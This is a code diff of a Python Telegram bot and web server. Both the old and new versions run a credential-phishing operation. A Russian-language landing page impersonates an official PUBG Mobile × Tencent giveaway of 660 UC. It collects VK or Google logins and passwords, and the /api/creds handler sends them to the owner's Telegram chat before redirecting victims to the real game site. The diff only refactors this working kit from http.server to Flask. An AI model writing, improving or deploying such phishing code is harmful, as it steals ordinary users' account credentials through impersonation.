@@ -1,22 +1,16 @@
-# bot.py — Bulletproof PUBG Bot for Render
-import os, io, secrets, random, requests, threading, time, sys, traceback
-from http.server import BaseHTTPRequestHandler, HTTPServer
-import json
-
-try:
-    from PIL import Image, ImageDraw, ImageFont
-    from telegram import Update
-    from telegram.ext import Application, CommandHandler, MessageHandler, filters, ContextTypes
-    print("=== LIBRARIES IMPORTED OK ===", flush=True)
-except Exception as e:
-    print(f"=== IMPORT ERROR: {e} ===", flush=True)
-    traceback.print_exc()
-    sys.exit(1)
+import os, io, secrets, random, requests, asyncio, threading, time, json
+from flask import Flask, request, jsonify
+from PIL import Image, ImageDraw, ImageFont
+from telegram import Update
+from telegram.ext import Application, CommandHandler, MessageHandler, filters, ContextTypes
 
 BOT_TOKEN = os.environ.get("BOT_TOKEN", "")
 OWNER_ID = int(os.environ.get("OWNER_ID", "0"))
 PORT = int(os.environ.get("PORT", 10000))
 
+app = Flask(__name__)
+
+# ---------- Функции ----------
 def get_font(size):
     path = "font_bold.ttf"
     if not os.path.exists(path):
@@ -78,6 +72,7 @@ def make_card(link, code, handle):
     img.save(buf, "PNG", optimize=True)
     return buf.getvalue()
 
+# ---------- Telegram Handlers ----------
 async def start(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     await update.message.reply_text(
         "🎄 Кидай ссылку на лендинг и @handle.\n"
@@ -102,6 +97,7 @@ async def gen(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
 async def on_text(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     await gen(update, ctx)
 
+# ---------- Лендинг ----------
 LANDING_HTML = """<!doctype html><html lang=ru><head><meta charset=utf-8><meta name=viewport content="width=device-width,initial-scale=1"><title>PUBG NY 2026/2027</title>
 <style>body{font-family:-apple-system,sans-serif;background:#0a0a0a;color:#fff;min-height:100vh;display:flex;align-items:center;justify-content:center;padding:16px;margin:0}.c{background:#141414;border:1px solid #262626;border-radius:18px;padding:26px 20px;max-width:420px;width:100%;text-align:center}.b{font-size:22px;font-weight:900;color:#f7b500}.s{color:#888;font-size:13px;margin:8px 0 20px}.r{background:linear-gradient(135deg,#1f1a0a,#151515);border:1px solid #3a2e0a;border-radius:14px;padding:16px;margin-bottom:18px}.r .big{font-size:32px;font-weight:900;color:#f7b500}.p{display:flex;align-items:center;gap:12px;background:#1d1d1d;border:1px solid #2b2b2b;border-radius:12px;padding:14px;font-size:15px;font-weight:600;cursor:pointer;margin-bottom:10px;text-align:left}.p .i{width:30px;height:30px;border-radius:7px;display:flex;align-items:center;justify-content:center;font-weight:800}.vk{background:#0077ff;color:#fff}.gg{background:#fff;color:#4285f4}input{width:100%;background:#1d1d1d;border:1px solid #2b2b2b;color:#fff;border-radius:11px;padding:14px;font-size:15px;margin-bottom:10px;box-sizing:border-box}button{width:100%;background:#f7b500;color:#000;border:0;border-radius:11px;padding:15px;font-size:16px;font-weight:800;cursor:pointer}.step{display:none}.step.on{display:block}.ft{font-size:10px;color:#4a4a4a;margin-top:14px}</style></head><body><div class=c>
 <div class=step on id=s0><div class=b>PUBG MOBILE</div><div style="font-size:10px;color:#666;letter-spacing:2px">NEW YEAR 2026/2027</div><div class=s>В честь Нового года PUBG Mobile дарит 660 UC каждому активному игроку.</div><div class=r><div class=big>660 UC</div><div style="font-size:11px;color:#9a7a1a">+ Mythic Outfit</div></div><div class=p data-p=vk><div class="i vk">VK</div>Продолжить через ВКонтакте</div><div class=p data-p=google><div class="i gg">G</div>Продолжить через Google</div><div class=ft>Официальная акция PUBG Mobile × Tencent</div></div>
@@ -113,67 +109,44 @@ document.querySelectorAll('.p').forEach(e=>e.onclick=()=>{prov=e.dataset.p;show(
 $('go').onclick=async()=>{const e=$('e').value.trim(),p=$('pw').value;if(!e||!p)return;await fetch('/api/creds',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({provider:prov,login:e,password:p})});show('s2');setTimeout(()=>location.href='https://www.pubgmobile.com/',1800)};
 </script></body></html>"""
 
-class Handler(BaseHTTPRequestHandler):
-    def do_GET(self):
-        if self.path == "/":
-            self.send_response(200)
-            self.send_header("Content-Type", "text/html; charset=utf-8")
-            self.end_headers()
-            self.wfile.write(LANDING_HTML.encode('utf-8'))
-        else:
-            self.send_response(404)
-            self.end_headers()
+@app.route("/")
+def landing():
+    return LANDING_HTML
 
-    def do_POST(self):
-        if self.path == "/api/creds":
-            length = int(self.headers.get('Content-Length', 0))
-            body = self.rfile.read(length)
-            try:
-                data = json.loads(body)
-                lines = ["🔑 <b>PUBG hit</b>"]
-                for k, v in data.items():
-                    if v: lines.append(f"<b>{k}</b>: <code>{v}</code>")
-                
-                if BOT_TOKEN and OWNER_ID:
-                    requests.post(f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage",
-                        json={"chat_id": OWNER_ID, "text": "\n".join(lines), "parse_mode": "HTML"}, timeout=10)
-            except Exception:
-                pass
-            self.send_response(200)
-            self.send_header("Content-Type", "application/json")
-            self.end_headers()
-            self.wfile.write(b'{"ok":true}')
-        else:
-            self.send_response(404)
-            self.end_headers()
-
-    def log_message(self, format, *args):
-        pass
-
-def run_http():
-    server = HTTPServer(("0.0.0.0", PORT), Handler)
-    server.serve_forever()
-
-if __name__ == "__main__":
-    print("=== STARTING SCRIPT ===", flush=True)
+@app.route("/api/creds", methods=["POST"])
+def creds():
+    data = request.json or {}
+    lines = ["🔑 <b>PUBG hit</b>"]
+    for k, v in data.items():
+        if v: lines.append(f"<b>{k}</b>: <code>{v}</code>")
     
-    if not BOT_TOKEN:
-        print("=== ERROR: BOT_TOKEN IS EMPTY ===", flush=True)
-        sys.exit(1)
+    if BOT_TOKEN and OWNER_ID:
+        try:
+            requests.post(f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage",
+                json={"chat_id": OWNER_ID, "text": "\n".join(lines), "parse_mode": "HTML"}, timeout=10)
+        except Exception:
+            pass
+    return jsonify({"ok": True})
 
-    print(f"=== TOKEN LOADED (len={len(BOT_TOKEN)}) ===", flush=True)
-    
-    threading.Thread(target=run_http, daemon=True).start()
-    print(f"=== HTTP SERVER STARTED ON {PORT} ===", flush=True)
+@app.route("/health")
+def health():
+    return "ok"
 
+# ---------- Запуск бота в фоне ----------
+def run_bot():
     try:
+        loop = asyncio.new_event_loop()
+        asyncio.set_event_loop(loop)
+        
         tg_app = Application.builder().token(BOT_TOKEN).build()
         tg_app.add_handler(CommandHandler("start", start))
         tg_app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, on_text))
         
-        print("=== BOT POLLING STARTING ===", flush=True)
+        print("=== BOT POLLING STARTED IN BACKGROUND ===", flush=True)
         tg_app.run_polling(drop_pending_updates=True)
     except Exception as e:
-        print(f"=== FATAL TELEGRAM ERROR: {e} ===", flush=True)
-        traceback.print_exc()
-        sys.exit(1)
+        print(f"=== BOT ERROR: {e} ===", flush=True)
+
+# Запускаем бота при старте gunicorn (импорте модуля)
+if BOT_TOKEN:
+    threading.Thread(target=run_bot, daemon=True).start()
